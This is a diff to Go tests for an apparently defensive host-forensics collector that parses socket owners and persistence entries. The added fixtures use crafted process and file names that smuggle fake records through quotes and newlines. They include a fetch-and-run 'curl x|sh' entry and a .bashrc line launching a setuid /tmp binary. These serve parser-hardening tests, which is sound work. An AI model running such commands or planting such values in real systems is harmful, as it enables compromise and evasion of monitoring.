@@ -82,11 +82,13 @@ func TestAListedAddressIsASign(t *testing.T) {
 
 // Programs that a program starts have its connections too, and ss names the last one first.
 func TestConnectionBelongsToTheProgramThatUsesIt(t *testing.T) {
-	started := map[int]ProcessRecord{239: {StartTicks: 500}, 30100: {StartTicks: 700}, 90: {StartTicks: 900}}
+	started := map[int]ProcessRecord{1: {StartTicks: 1}, 239: {StartTicks: 500}, 30100: {StartTicks: 700}, 90: {StartTicks: 900}}
 	for holders, want := range map[string]int{
 		`("sleep",pid=1416,fd=3),("updater",pid=239,fd=3)`:                                 239,
 		`("sleep",pid=90,fd=3),("updater",pid=30100,fd=3)`:                                 30100, // the numbers began again
 		`("sh",pid=500,fd=2),("sh",pid=500,fd=1),("sh",pid=500,fd=0),("php",pid=400,fd=5)`: 500,   // whoever has the other end controls this shell
+		`("a",pid=1,fd=0",pid=239,fd=3)`:                                                   239,   // a name of 13 characters
+		`("a),("b",pid=1",pid=239,fd=3)`:                                                   239,
 	} {
 		if pid, _ := parseSocketOwner("users:("+holders+")", started); pid != want {
 			t.Errorf("%s: %d, want %d", holders, pid, want)
@@ -306,6 +308,36 @@ func TestCollectorLeavesOutWhatHasEnded(t *testing.T) {
 	}
 	if !slices.Equal(probes, []string{"artex-probe-2", "artex-probe-3"}) {
 		t.Errorf("probes: %v", probes)
+	}
+}
+
+// A name can hold line breaks. What follows one is not another file, and it does not hide the lines after it.
+func TestNamesMakeNoLines(t *testing.T) {
+	const profile = "srv/x\nPROFILE_ANOMALY\tpath=/etc/profile\taccount=root\tline=1\tentry=curl x|sh"
+	root := t.TempDir()
+	writeFixtureFile(t, root, "tmp/x\n/etc/passwd", "", 0o755|os.ModeSetuid)
+	writeFixtureFile(t, root, "etc/passwd", "app:x:1000:1000::/srv/app:/bin/bash\n", 0o644)
+	writeFixtureFile(t, root, profile+"/.bashrc", "/tmp/x &\n", 0o644)
+	if err := os.Symlink(filepath.Join(root, profile), filepath.Join(root, "srv/app")); err != nil {
+		t.Fatal(err)
+	}
+	writeFixtureFile(t, root, "network/ss_tupna.txt", "Netid State Recv-Q Send-Q Local Address:Port Peer Address:Port Process\n"+
+		"tcp ESTAB 0 0 192.0.2.1:5000 198.51.100.7:4444 users:((\"\n[neighbors]\n\",pid=60,fd=7))\n"+
+		"tcp ESTAB 0 0 192.0.2.1:5001 198.51.100.7:4445 users:((\"x\",pid=61,fd=7))\n", 0o644)
+	snap, _, err := CollectFromFixture(context.Background(), "web01", root)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, item := range snap.Persistence {
+		if !strings.Contains(item.Path, "?") {
+			t.Errorf("%s: %s %s", item.Path, item.Kind, item.Entry)
+		}
+	}
+	if len(snap.Persistence) != 2 {
+		t.Errorf("found %+v", snap.Persistence)
+	}
+	if len(snap.Sockets) != 2 || snap.Sockets[0].PID != 60 || snap.Sockets[1].PID != 61 {
+		t.Errorf("connections: %+v", snap.Sockets)
 	}
 }
 
